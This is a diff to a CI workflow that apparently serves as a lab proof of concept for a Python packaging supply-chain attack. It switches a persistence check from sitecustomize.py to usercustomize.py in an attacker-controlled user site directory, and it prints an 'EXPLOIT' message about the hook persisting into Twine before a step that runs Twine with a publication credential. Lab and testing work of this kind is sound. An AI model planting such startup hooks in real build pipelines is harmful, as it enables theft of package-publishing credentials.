@@ -53,10 +53,10 @@ jobs:
           rm -rf dist
           PYTHONUSERBASE="${evil_user}" python3 -m build .
           selected="$(PYTHONUSERBASE="${evil_user}" python3 -c 'import build; print(build.__version__)')"
-          test -f "${evil_user}/lib/python3.14/site-packages/sitecustomize.py" \
-            || test -n "$(find "${evil_user}" -name sitecustomize.py -print -quit)"
+          test -f "${evil_user}/lib/python3.14/site-packages/usercustomize.py" \
+            || test -n "$(find "${evil_user}" -name usercustomize.py -print -quit)"
           test ! -e "${LAB_ROOT}/builder-token.txt"
-          echo "EXPLOIT: unchanged install selected build ${selected}; sitecustomize persists for Twine"
+          echo "EXPLOIT: unchanged install selected build ${selected}; usercustomize persists for Twine"
           test "${selected}" = '1.6.2'
 
       - name: IMPACT - start Twine with publication credential
